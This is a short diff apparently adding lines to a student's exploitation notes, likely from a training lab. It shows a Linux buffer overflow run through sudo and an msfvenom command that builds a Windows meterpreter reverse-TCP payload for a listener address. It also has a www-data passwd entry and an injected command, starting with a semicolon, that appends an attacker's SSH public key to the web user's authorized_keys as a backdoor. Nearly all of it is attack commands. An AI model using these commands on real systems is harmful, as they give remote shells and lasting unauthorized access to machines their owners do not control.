@@ -119,4 +119,12 @@ add + buf in print statement
 sudo ./func <<< $(python lin_buf.py)
 
 
+
+Windows:
+
+msfvenom -p windows/meterpreter/reverse_tcp lhost=10.50.26.45 lport=4444 -b "\x00" -f python
+
+www-data:x:33:33:www-data:/var/www:/bin/bash
+
+; echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDPQXLFnZxl1JlSgGGtTwUUfMHvsVV20ISA1EZfA04OaX+k5EEifA83bBwsuaM/EkPFvLyi8jL3bmxGnNx/PxR7VXfprON+h3qoqmn9dJbGgwGwXSYmF+XC1Om2lZx2N61gOCtkb7mqq2BHo6b3WUB5yvPlCIWM31TwAzzJzLsW5DpIxUGaKt9o0h4ux/LRbayLQWVISRJp8TZUliKdSGyKe3mi1F9OKu7d7Huhh8suOoF14mdTygWy7iyD2AvHzzOrrmT0P9qNmKiJW7lYHVNkGjc+Jagg0wtLqMVRXiVtOIZ7VNrqCAYWQ1p9mlOXBhb2GYXhQ2OKfVdHaNj5jrvz student@lin-ops" >> /var/www/.ssh/authorized_keys
 ```
